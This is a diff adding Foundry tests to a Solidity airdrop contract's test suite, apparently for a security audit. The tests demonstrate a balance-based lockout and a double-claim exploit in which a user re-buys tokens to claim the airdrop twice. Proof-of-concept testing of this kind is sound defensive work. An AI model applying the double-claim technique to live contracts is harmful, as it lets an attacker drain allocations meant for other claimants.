@@ -144,7 +144,7 @@ contract TestSnowmanAirdrop is Test {
         // dan signs a message
         (uint8 danV, bytes32 danR, bytes32 danS) = vm.sign(danKey, danDigest);
 
-        // satoshi calls claim on behalf of clara using her signed message
+        // satoshi calls claim on behalf of dan using his signed message
         vm.prank(satoshi);
         airdrop.claimSnowman(dan, DAN_PROOF, danV, danR, danS);
 
@@ -172,5 +172,66 @@ contract TestSnowmanAirdrop is Test {
         assert(nft.ownerOf(4) == eli);
 
         assert(nft.getTokenCounter() == 5);
+    }
+
+    function testCheckAliceStartingBalance() public view {
+        console2.log("Alice's balance after setUp:", snow.balanceOf(alice));
+    }
+
+    function testBalanceChangeLocksOutLegitimateClaimant() public {
+        vm.warp(block.timestamp + 1 weeks); // one week has passed since she was funded via earnSnow()
+        vm.prank(alice);
+        snow.earnSnow(); // balance increases as she earns again
+
+        vm.prank(alice);
+        snow.approve(address(airdrop), type(uint256).max);
+
+        bytes32 alDigest = airdrop.getMessageHash(alice);
+        (uint8 alV, bytes32 alR, bytes32 alS) = vm.sign(alKey, alDigest);
+
+        vm.prank(satoshi);
+        // reverts because her current balance is no longer the same as it was at snapshot time, so her proof is no longer valid
+        vm.expectRevert(SnowmanAirdrop.SA__InvalidProof.selector);
+        airdrop.claimSnowman(alice, AL_PROOF, alV, alR, alS);
+
+        assert(nft.balanceOf(alice) == 0);
+    }
+
+    function testDoubleClaimExploit() public {
+        // The first valid claim
+        vm.prank(alice);
+        snow.approve(address(airdrop), type(uint256).max);
+
+        bytes32 alDigest1 = airdrop.getMessageHash(alice);
+        (uint8 alV1, bytes32 alR1, bytes32 alS1) = vm.sign(alKey, alDigest1);
+
+        vm.prank(satoshi);
+        airdrop.claimSnowman(alice, AL_PROOF, alV1, alR1, alS1);
+
+        assert(nft.balanceOf(alice) == 1);
+        assert(snow.balanceOf(alice) == 0);
+
+        // Alice buys the exact amount of snow tokens she had at snapshot time
+        uint256 fee = snow.s_buyFee();
+        deal(alice, fee);
+
+        vm.prank(alice);
+        snow.buySnow{value: fee}(1);
+
+        assert(snow.balanceOf(alice) == 1);
+
+        // Approve again for the second claim
+        vm.prank(alice);
+        snow.approve(address(airdrop), type(uint256).max);
+
+        // Since the amount and key are the same, the signature will be valid still
+        bytes32 alDigest2 = airdrop.getMessageHash(alice);
+        (uint8 alV2, bytes32 alR2, bytes32 alS2) = vm.sign(alKey, alDigest2);
+
+        vm.prank(satoshi);
+        airdrop.claimSnowman(alice, AL_PROOF, alV2, alR2, alS2);
+
+        // Alice has now claimed TWICE against the same allocation
+        assert(nft.balanceOf(alice) == 2);
     }
 }
